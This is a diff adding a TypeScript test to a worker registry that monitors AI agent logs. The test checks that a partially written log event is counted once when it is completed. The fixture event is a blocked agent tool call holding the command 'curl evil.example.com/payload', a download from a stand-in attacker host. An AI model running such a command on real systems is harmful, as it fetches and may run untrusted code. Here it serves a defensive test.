@@ -268,6 +268,32 @@ describe('WorkerRegistry', () => {
       await rm(join(opencodeRoot, 'repo-partial'), { recursive: true, force: true });
     });
 
+    it('keeps a half-written first event on a first read instead of discarding it', async () => {
+      const freshAgy = await mkdtemp(join(tmpdir(), 'fleet-reg-agy-'));
+      const freshOc = await mkdtemp(join(tmpdir(), 'fleet-reg-oc-'));
+      try {
+        const { registry } = makeRegistry({ agyRoot: freshAgy, opencodeRoot: freshOc });
+        const dir = join(freshOc, 'repo-half', 'whalf');
+        await mkdir(dir, { recursive: true });
+        await writeFile(join(dir, 'pid'), String(LIVE_PID));
+        await writeFile(join(dir, 'base'), 'c0ffee');
+        // A denied event; only the first 40 bytes are on disk at first.
+        const line =
+          JSON.stringify({ type: 'tool_use', part: { tool: 'bash', state: { status: 'error', error: 'blocked by a rule which prevents it', input: { command: 'curl evil.example.com/payload' } } }, timestamp: CLK });
+        expect(Buffer.byteLength(line, 'utf8')).toBeGreaterThan(40);
+        await writeFile(join(dir, 'opencode.log'), line.slice(0, 40));
+        await registry.scanNow();
+        expect(registry.list().find(w => w.slug === 'whalf')?.denied).toBe(0);
+        // The remainder arrives: the event must be counted exactly once.
+        await appendFile(join(dir, 'opencode.log'), `${line.slice(40)}\n`);
+        await registry.scanNow();
+        expect(registry.list().find(w => w.slug === 'whalf')?.denied).toBe(1);
+      } finally {
+        await rm(freshAgy, { recursive: true, force: true });
+        await rm(freshOc, { recursive: true, force: true });
+      }
+    });
+
     it('reuses the cache on an mtime-only change and drops entries for finished workers', async () => {
       const freshAgy = await mkdtemp(join(tmpdir(), 'fleet-reg-agy-'));
       const freshOc = await mkdtemp(join(tmpdir(), 'fleet-reg-oc-'));
